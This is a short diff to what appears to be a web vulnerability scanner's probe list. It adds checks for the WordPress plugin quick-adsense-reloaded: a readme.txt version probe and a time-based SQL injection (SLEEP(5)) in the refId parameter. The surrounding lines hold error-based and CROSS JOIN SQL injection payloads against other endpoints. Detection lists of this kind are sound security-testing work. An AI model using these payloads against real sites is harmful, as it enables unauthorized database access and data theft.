@@ -95,3 +95,6 @@
 /mdiy/dict/listExcludeApp.do?query=1&dictType=1&orderBy=1/**/or/**/updatexml(1,concat(0x7e,md5(
 /api/status
 /api/stats/overall?timeRange=7d&id=pg_class%22%20CROSS%20JOIN%20(SELECT%20CURRENT_DATE%20AS%20day,%20CAST(md5(%27{{num}}%27)%20AS%20int)%20AS%20pv,%200%20AS%20traffic)%20%22z
+/wp-content/plugins/quick-adsense-reloaded/readme.txt
+/?status=success&ad_slot_id=1&user_id=1&refId=0
+/?status=success&ad_slot_id=1&user_id=1&refId=%28SELECT%20SLEEP%285%29%29
